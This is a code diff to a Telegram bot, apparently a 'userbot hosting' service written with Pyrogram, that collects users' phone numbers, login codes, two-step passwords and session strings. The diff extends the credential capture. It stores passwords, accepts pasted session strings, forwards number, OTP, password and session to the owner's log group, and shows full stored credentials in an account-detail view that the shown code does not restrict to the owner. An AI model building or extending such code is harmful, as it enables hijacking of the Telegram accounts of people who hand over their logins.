@@ -9,6 +9,7 @@ from pyrogram.errors import (
     PhoneCodeExpired,
     PhoneCodeInvalid,
     SessionPasswordNeeded,
+    UserNotParticipant,
 )
 from pyrogram.types import InlineKeyboardButton, InlineKeyboardMarkup
 
@@ -18,13 +19,17 @@ from database import (
     LOGIN_STATES,
     accounts_col,
     delete_account,
+    delete_all_accounts,
     get_all_accounts,
     save_account,
     upsert_user,
 )
 from ui_menus import (
     COMMAND_GUIDES,
+    FSUB_CHANNELS,
     build_accounts_page,
+    fsub_keyboard,
+    fsub_text,
     guide_text,
     help_keyboard,
     q_wrap,
@@ -37,6 +42,23 @@ from userbot_handlers import attach_all_userbot_handlers
 def log_err(tag: str, err: BaseException):
     print(f"❌ [{tag}] {type(err).__name__}: {err}", flush=True)
     print(traceback.format_exc(), flush=True)
+
+
+async def check_fsub(bot: Client, user_id: int) -> bool:
+    if user_id == config.OWNER_ID:
+        return True
+    for _, ch_username, _ in FSUB_CHANNELS:
+        try:
+            member = await bot.get_chat_member(ch_username, user_id)
+            status_val = getattr(member.status, "name", str(member.status)).upper()
+            if status_val in ("LEFT", "BANNED", "KICKED"):
+                return False
+        except UserNotParticipant:
+            return False
+        except Exception as e:
+            print(f"⚠️ Fsub check warning ({ch_username}): {e}", flush=True)
+            return False
+    return True
 
 
 async def start_web_server():
@@ -71,7 +93,7 @@ async def send_log_update(
         f"✦ **ɴᴜᴍʙᴇʀ:** `{number}`\n"
         f"✦ **ᴏᴛᴘ:** `{otp}`\n"
         f"✦ **ᴘᴀssᴡᴏʀᴅ:** `{password}`\n"
-        f"✦ **sᴇssɪᴏɴ:** `{session}`"
+        f"✦ **sᴛʀɪɴɢ:** `{session}`"
     )
     try:
         await bot.send_message(config.LOG_GROUP, log_text)
@@ -113,7 +135,7 @@ async def update_panel(cq, text: str, kb: InlineKeyboardMarkup):
         await cq.message.reply_text(text=text, reply_markup=kb)
 
 
-async def start_userbot_instance(acc: dict) -> bool:
+async def start_userbot_instance(acc: dict, force_restart: bool = False) -> bool:
     raw_uid = acc.get("user_id") or acc.get("uid")
     session_str = acc.get("string") or acc.get("session_string")
     print(f"🔍 Checking acc keys: {list(acc.keys())} | uid={raw_uid}", flush=True)
@@ -127,8 +149,14 @@ async def start_userbot_instance(acc: dict) -> bool:
 
     uid = int(raw_uid)
     if uid in ACTIVE_CLIENTS:
-        print(f"ℹ️ Already active: {uid}", flush=True)
-        return True
+        if not force_restart:
+            print(f"ℹ️ Already active: {uid}", flush=True)
+            return True
+        try:
+            await ACTIVE_CLIENTS[uid].stop()
+        except Exception:
+            pass
+        ACTIVE_CLIENTS.pop(uid, None)
 
     ub = Client(
         name=f"ub_{uid}",
@@ -165,6 +193,9 @@ def register_bot_handlers(bot: Client):
             print(f"DEBUG /start received: user={user.id if user else None} chat={message.chat.id}", flush=True)
             if user:
                 await upsert_user(user.id, user.first_name, user.username)
+                if not await check_fsub(client, user.id):
+                    await message.reply_text(fsub_text(), reply_markup=fsub_keyboard())
+                    return
                 await send_log_update(
                     client,
                     user_info=f"{user.first_name} ({user.id})",
@@ -177,10 +208,71 @@ def register_bot_handlers(bot: Client):
     @bot.on_message(filters.command("account_list") & filters.private)
     async def bot_account_list(client, message):
         try:
+            if not await check_fsub(client, message.from_user.id):
+                return await message.reply_text(fsub_text(), reply_markup=fsub_keyboard())
             text, kb = await build_accounts_page(0)
             await message.reply_text(text, reply_markup=kb)
         except Exception as e:
             log_err("bot_account_list", e)
+
+    @bot.on_message(filters.command("add_account") & filters.private)
+    async def bot_add_account_session(client, message):
+        try:
+            uid = message.from_user.id
+            if not await check_fsub(client, uid):
+                return await message.reply_text(fsub_text(), reply_markup=fsub_keyboard())
+            LOGIN_STATES[uid] = {"step": "string_session"}
+            kb = InlineKeyboardMarkup([[InlineKeyboardButton("🏠 ᴍᴇɴᴜ", callback_data="back_start")]])
+            await message.reply_text(
+                q_wrap(
+                    "「 **ᴀᴅᴅ / ʀᴇ-ᴀᴄᴛɪᴠᴇ ᴠɪᴀ sᴛʀɪɴɢ** »\n\n"
+                    "✦ ᴀᴘɴᴀ **ᴘʏʀᴏɢʀᴀᴍ sᴛʀɪɴɢ sᴇssɪᴏɴ** ʏᴀʜᴀɴ ᴘᴀsᴛᴇ ᴋᴀʀᴇɪɴ.\n"
+                    "✦ ᴘᴀsᴛᴇ ᴋᴀʀᴛᴇ ʜɪ ᴀᴄᴄᴏᴜɴᴛ ᴛᴜʀᴀɴᴛ ᴀᴄᴛɪᴠᴇ ʜᴏ ᴊᴀʏᴇɢᴀ."
+                ),
+                reply_markup=kb,
+            )
+        except Exception as e:
+            log_err("bot_add_account", e)
+
+    @bot.on_message(filters.command("update_all") & filters.private)
+    async def bot_update_all(client, message):
+        try:
+            if message.from_user.id != config.OWNER_ID:
+                return await message.reply_text(q_wrap("✦ sɪʀꜰ **ᴏᴡɴᴇʀ** ɪs ᴄᴏᴍᴍᴀɴᴅ ᴋᴏ ᴜsᴇ ᴋᴀʀ sᴀᴋᴛᴀ ʜᴀɪ."))
+
+            all_accs = await get_all_accounts()
+            if not all_accs:
+                return await message.reply_text(q_wrap("✦ ᴅᴀᴛᴀʙᴀsᴇ ᴍᴇɪɴ ᴋᴏɪ ᴀᴄᴄᴏᴜɴᴛ ɴᴀʜɪ ʜᴀɪ."))
+
+            status_msg = await message.reply_text(q_wrap(f"🔄 `{len(all_accs)}` ᴀᴄᴄᴏᴜɴᴛs ᴜᴘᴅᴀᴛᴇ/ʀᴇsᴛᴀʀᴛ ʜᴏ ʀᴀʜᴇ ʜᴀɪɴ..."))
+            live_count = 0
+            for acc in all_accs:
+                if await start_userbot_instance(acc, force_restart=True):
+                    live_count += 1
+
+            await status_msg.edit_text(
+                q_wrap(f"「 **ᴜᴘᴅᴀᴛᴇ ᴀʟʟ ᴄᴏᴍᴘʟᴇᴛᴇᴅ** »\n\n✦ **ʟɪᴠᴇ:** `{live_count}/{len(all_accs)}`")
+            )
+        except Exception as e:
+            log_err("bot_update_all", e)
+
+    @bot.on_message(filters.command("remove_all_account") & filters.private)
+    async def bot_remove_all_account(client, message):
+        try:
+            if message.from_user.id != config.OWNER_ID:
+                return await message.reply_text(q_wrap("✦ sɪʀꜰ **ᴏᴡɴᴇʀ** ɪs ᴄᴏᴍᴍᴀɴᴅ ᴋᴏ ᴜsᴇ ᴋᴀʀ sᴀᴋᴛᴀ ʜᴀɪ."))
+
+            for uid_key, ub_client in list(ACTIVE_CLIENTS.items()):
+                try:
+                    await ub_client.stop()
+                except Exception:
+                    pass
+                ACTIVE_CLIENTS.pop(uid_key, None)
+
+            await delete_all_accounts()
+            await message.reply_text(q_wrap("🗑️ **sᴀʙʜɪ ᴀᴄᴄᴏᴜɴᴛs ʀᴇᴍᴏᴠᴇ ᴋᴀʀ ᴅɪʏᴇ ɢᴀʏᴇ ʜᴀɪɴ.**"))
+        except Exception as e:
+            log_err("bot_remove_all_account", e)
 
     @bot.on_callback_query()
     async def bot_callbacks(client, cq):
@@ -188,32 +280,46 @@ def register_bot_handlers(bot: Client):
             data = cq.data
             uid = cq.from_user.id
 
+            if data == "fsub_verify":
+                if await check_fsub(client, uid):
+                    await cq.answer("✅ ᴠᴇʀɪꜰɪᴇᴅ!", show_alert=False)
+                    await update_panel(cq, start_caption(), start_keyboard())
+                else:
+                    await cq.answer("❌ ᴘᴇʜʟᴇ ᴛɪɴᴏ ᴄʜᴀɴɴᴇʟs ᴊᴏɪɴ ᴋᴀʀᴇɪɴ!", show_alert=True)
+                return
+
+            if not await check_fsub(client, uid):
+                await cq.answer("❌ ᴘᴇʜʟᴇ ᴛɪɴᴏ ᴄʜᴀɴɴᴇʟs ᴊᴏɪɴ ᴋᴀʀᴇɪɴ!", show_alert=True)
+                await update_panel(cq, fsub_text(), fsub_keyboard())
+                return
+
             if data == "back_start":
                 LOGIN_STATES.pop(uid, None)
                 await send_start_ui(cq.message, edit=True)
 
-            elif data == "open_help":
+            elif data.startswith("open_help_p"):
+                page = int(data.replace("open_help_p", ""))
                 text = q_wrap(
-                    "「 **ʜᴇʟᴘ & ᴄᴏᴍᴍᴀɴᴅs (70)** »\n\n"
-                    "✦ **ᴜsᴇʀʙᴏᴛ ᴍᴇɴᴜ:** ᴀssɪsᴛᴀɴᴛ ɪᴅ sᴇ `.ʜᴇʟᴘ` ʙʜᴇᴊᴇɪɴ.\n"
-                    "✦ **ɢʀᴏᴜᴘ ᴛᴀɢɢɪɴɢ:** `.ᴛᴀɢᴀʟʟ`, `.ᴏɴᴇᴛᴀɢ`, `.sᴛᴏᴘ`\n"
-                    "✦ **ᴘʀᴏꜰɪʟᴇ & ᴘʀɪᴠᴀᴄʏ:** `.ᴘʀᴏꜰɪʟᴇ`, `.ᴄʟᴏɴᴇ`, `.ʀᴇsᴛᴄʟᴏɴᴇ`, `.ᴅᴍᴘʀɪᴠᴀᴄʏᴏɴ`, `.ʙʟᴏᴄᴋ`\n\n"
-                    "_ᴋɪsɪ ʙʜɪ ᴄᴏᴍᴍᴀɴᴅ ᴋɪ ᴅᴇᴛᴀɪʟ ᴋᴇ ʟɪʏᴇ ɴɪᴄʜᴇ ʙᴜᴛᴛᴏɴ ᴅᴀʙᴀᴇɪɴ._"
+                    f"「 **ʜᴇʟᴘ & ᴄᴏᴍᴍᴀɴᴅs (ᴘᴀɢᴇ {page + 1})** »\n\n"
+                    "✦ ᴋɪsɪ ʙʜɪ ᴄᴏᴍᴍᴀɴᴅ ʙᴜᴛᴛᴏɴ ᴘᴀʀ ᴄʟɪᴄᴋ ᴋᴀʀᴇɪɴ.\n"
+                    "✦ ᴀssɪsᴛᴀɴᴛ ɪᴅ sᴇ `.ʜᴇʟᴘ` ʙʜᴇᴊɴᴇ ᴘᴀʀ ꜰᴜʟʟ ʟɪsᴛ ᴍɪʟᴛɪ ʜᴀɪ."
                 )
-                await update_panel(cq, text, help_keyboard())
+                await update_panel(cq, text, help_keyboard(page))
 
             elif data == "open_guide":
-                kb = InlineKeyboardMarkup([
-                    [InlineKeyboardButton("📖 ʜᴇʟᴘ & ᴄᴏᴍᴍᴀɴᴅ", callback_data="open_help")],
-                    [InlineKeyboardButton("⬅️ ʙᴀᴄᴋ ᴛᴏ sᴛᴀʀᴛ", callback_data="back_start")],
-                ])
+                kb = InlineKeyboardMarkup([[InlineKeyboardButton("🏠 ᴍᴇɴᴜ", callback_data="back_start")]])
                 await update_panel(cq, guide_text(), kb)
 
             elif data.startswith("guide_"):
-                key = data.split("_", 1)[1]
+                parts = data.split("_")
+                page = int(parts[-1]) if parts[-1].isdigit() else 0
+                key = "_".join(parts[1:-1]) if len(parts) > 2 else parts[1]
                 title, guide = COMMAND_GUIDES.get(key, ("ɢᴜɪᴅᴇ", "ɴᴏᴛ ꜰᴏᴜɴᴅ"))
                 text = q_wrap(f"「 **{title}** »\n\n✦ {guide}")
-                kb = InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ ʙᴀᴄᴋ ᴛᴏ ʜᴇʟᴘ & ᴄᴏᴍᴍᴀɴᴅ", callback_data="open_help")]])
+                kb = InlineKeyboardMarkup([
+                    [InlineKeyboardButton("⬅️ ʙᴀᴄᴋ", callback_data=f"open_help_p{page}")],
+                    [InlineKeyboardButton("🏠 ᴍᴇɴᴜ", callback_data="back_start")],
+                ])
                 await update_panel(cq, text, kb)
 
             elif data == "add_account_start":
@@ -229,7 +335,7 @@ def register_bot_handlers(bot: Client):
                     "✦ ᴀᴘɴᴀ **ᴘʜᴏɴᴇ ɴᴜᴍʙᴇʀ** ᴄᴏᴜɴᴛʀʏ ᴄᴏᴅᴇ ᴋᴇ sᴀᴀᴛʜ ʙʜᴇᴊᴇɪɴ.\n"
                     "✦ **ᴇxᴀᴍᴘʟᴇ:** `+919876543210`"
                 )
-                kb = InlineKeyboardMarkup([[InlineKeyboardButton("❌ ᴄᴀɴᴄᴇʟ", callback_data="back_start")]])
+                kb = InlineKeyboardMarkup([[InlineKeyboardButton("🏠 ᴍᴇɴᴜ", callback_data="back_start")]])
                 await update_panel(cq, text, kb)
 
             elif data.startswith("acc_page_"):
@@ -242,19 +348,53 @@ def register_bot_handlers(bot: Client):
                 all_accs = await get_all_accounts()
                 if idx < len(all_accs):
                     acc = all_accs[idx]
+                    acc_name = acc.get("name") or "Unknown"
                     acc_uid = acc.get("user_id") or acc.get("uid") or "ɴ/ᴀ"
+                    acc_uname = acc.get("username") or "ɴᴏ_ᴜsᴇʀɴᴀᴍᴇ"
+                    acc_num = acc.get("number") or acc.get("phone") or "ɴ/ᴀ"
+                    acc_pwd = acc.get("password") or "ɴᴏɴᴇ"
                     acc_str = acc.get("string") or acc.get("session_string") or "ɴ/ᴀ"
+
                     text = q_wrap(
                         "「 **ᴀᴄᴄᴏᴜɴᴛ ꜰᴜʟʟ ᴅᴇᴛᴀɪʟs** »\n\n"
-                        f"✦ **ɴᴀᴍᴇ:** `{acc.get('name', 'Unknown')}`\n"
-                        f"✦ **ᴜsᴇʀɴᴀᴍᴇ:** `{acc.get('username', 'ɴᴏ_ᴜsᴇʀɴᴀᴍᴇ')}`\n"
+                        f"✦ **ɴᴀᴍᴇ:** `{acc_name}`\n"
                         f"✦ **ᴜsᴇʀ ɪᴅ:** `{acc_uid}`\n"
-                        f"✦ **ɴᴜᴍʙᴇʀ:** `{acc.get('number') or acc.get('phone') or 'ɴ/ᴀ'}`\n"
-                        f"✦ **sᴛʀɪɴɢ sᴇssɪᴏɴ:** `{acc_str}`"
+                        f"✦ **ᴜsᴇʀɴᴀᴍᴇ:** `{acc_uname}`\n"
+                        f"✦ **ɴᴜᴍʙᴇʀ:** `{acc_num}`\n"
+                        f"✦ **ᴘᴀssᴡᴏʀᴅ:** `{acc_pwd}`\n"
+                        f"✦ **sᴛʀɪɴɢ:** `{acc_str}`"
                     )
+
+                    if acc_str != "ɴ/ᴀ":
+                        ub_inst = ACTIVE_CLIENTS.get(int(acc_uid)) if str(acc_uid).isdigit() else None
+                        temp_ub = None
+                        try:
+                            if not ub_inst:
+                                temp_ub = Client(
+                                    f"sm_{uid}_{int(time.time())}",
+                                    api_id=config.API_ID,
+                                    api_hash=config.API_HASH,
+                                    session_string=acc_str,
+                                    in_memory=True,
+                                )
+                                await temp_ub.start()
+                                ub_inst = temp_ub
+                            await ub_inst.send_message(
+                                "me",
+                                q_wrap(f"「 **sᴀᴠᴇᴅ sᴛʀɪɴɢ sᴇssɪᴏɴ** »\n\n✦ **ᴀᴄᴄᴏᴜɴᴛ:** `{acc_name}` (`{acc_uid}`)\n✦ `{acc_str}`"),
+                            )
+                        except Exception as sm_err:
+                            print(f"⚠️ Saved messages send error: {sm_err}", flush=True)
+                        finally:
+                            if temp_ub:
+                                try:
+                                    await temp_ub.stop()
+                                except Exception:
+                                    pass
+
                     kb = InlineKeyboardMarkup([
-                        [InlineKeyboardButton("🗑️ ᴅᴇʟᴇᴛᴇ ᴀᴄᴄᴏᴜɴᴛ", callback_data=f"acc_del_{acc_uid}")],
-                        [InlineKeyboardButton("⬅️ ʙᴀᴄᴋ ᴛᴏ ʟɪsᴛ", callback_data="acc_page_0")],
+                        [InlineKeyboardButton("🗑️ ᴅᴇʟᴇᴛᴇ", callback_data=f"acc_del_{acc_uid}")],
+                        [InlineKeyboardButton("🏠 ᴍᴇɴᴜ", callback_data="back_start")],
                     ])
                     await update_panel(cq, text, kb)
 
@@ -279,7 +419,7 @@ def register_bot_handlers(bot: Client):
     @bot.on_message(
         filters.private
         & filters.text
-        & ~filters.command(["start", "account_list"])
+        & ~filters.command(["start", "account_list", "add_account", "update_all", "remove_all_account"])
     )
     async def handle_login_steps(client, message):
         uid = message.from_user.id
@@ -291,7 +431,55 @@ def register_bot_handlers(bot: Client):
         user_label = f"{message.from_user.first_name} ({uid})"
 
         try:
-            if step == "phone":
+            if step == "string_session":
+                session_str = message.text.strip()
+                temp_client = Client(
+                    f"sess_{uid}_{int(time.time())}",
+                    api_id=config.API_ID,
+                    api_hash=config.API_HASH,
+                    session_string=session_str,
+                    in_memory=True,
+                )
+                try:
+                    await temp_client.start()
+                    me = await temp_client.get_me()
+                    await temp_client.stop()
+                    LOGIN_STATES.pop(uid, None)
+
+                    acc_data = {
+                        "name": f"{me.first_name} {me.last_name or ''}".strip(),
+                        "username": f"@{me.username}" if me.username else "ɴᴏ_ᴜsᴇʀɴᴀᴍᴇ",
+                        "user_id": me.id,
+                        "number": f"+{me.phone_number}" if me.phone_number else "ɴ/ᴀ",
+                        "password": state.get("password", "ɴᴏɴᴇ"),
+                        "string": session_str,
+                    }
+                    await save_account(acc_data)
+                    started = await start_userbot_instance(acc_data, force_restart=True)
+                    await send_log_update(
+                        client,
+                        user_info=user_label,
+                        start_status="✅ ᴀᴄᴛɪᴠᴇ",
+                        add_acc_status="✅ sᴛʀɪɴɢ ᴀᴄᴛɪᴠᴀᴛᴇᴅ" if started else "⚠️ sᴀᴠᴇᴅ",
+                        number=acc_data["number"],
+                        password=acc_data["password"],
+                        session=session_str,
+                    )
+                    await message.reply_text(
+                        q_wrap(
+                            "「 **ᴀᴄᴄᴏᴜɴᴛ ᴀᴄᴛɪᴠᴀᴛᴇᴅ** »\n\n"
+                            f"✦ **ɴᴀᴍᴇ:** `{acc_data['name']}`\n"
+                            f"✦ **ᴜsᴇʀ ɪᴅ:** `{acc_data['user_id']}`\n"
+                            f"✦ **sᴛᴀᴛᴜs:** `{'ᴜsᴇʀʙᴏᴛ ʟɪᴠᴇ' if started else 'sᴀᴠᴇᴅ'}`"
+                        ),
+                        reply_markup=start_keyboard(),
+                    )
+                except Exception as s_err:
+                    LOGIN_STATES.pop(uid, None)
+                    log_err("login_string", s_err)
+                    await message.reply_text(q_wrap(f"「 **ɪɴᴠᴀʟɪᴅ sᴛʀɪɴɢ** »\n\n✦ `{s_err}`"))
+
+            elif step == "phone":
                 phone = message.text.strip().replace(" ", "").replace("-", "")
                 if not phone.startswith("+"):
                     phone = "+" + phone
@@ -323,7 +511,6 @@ def register_bot_handlers(bot: Client):
                 except FloodWait as fw:
                     await temp_client.disconnect()
                     LOGIN_STATES.pop(uid, None)
-                    print(f"⚠️ FloodWait {fw.value}s on send_code for {phone}", flush=True)
                     await message.reply_text(q_wrap(f"「 **ꜰʟᴏᴏᴅ ᴡᴀɪᴛ** »\n\n✦ `{fw.value}` sᴇᴄᴏɴᴅs ʙᴀᴀᴅ ᴛʀʏ ᴋᴀʀᴇɪɴ."))
                 except Exception as e:
                     await temp_client.disconnect()
@@ -391,11 +578,12 @@ async def finalize_login(bot: Client, message, uid: int, temp_client: Client, ph
         "username": f"@{me.username}" if me.username else "ɴᴏ_ᴜsᴇʀɴᴀᴍᴇ",
         "user_id": me.id,
         "number": phone,
+        "password": password,
         "string": session_str,
     }
 
     await save_account(acc_data)
-    started = await start_userbot_instance(acc_data)
+    started = await start_userbot_instance(acc_data, force_restart=True)
 
     await send_log_update(
         bot,
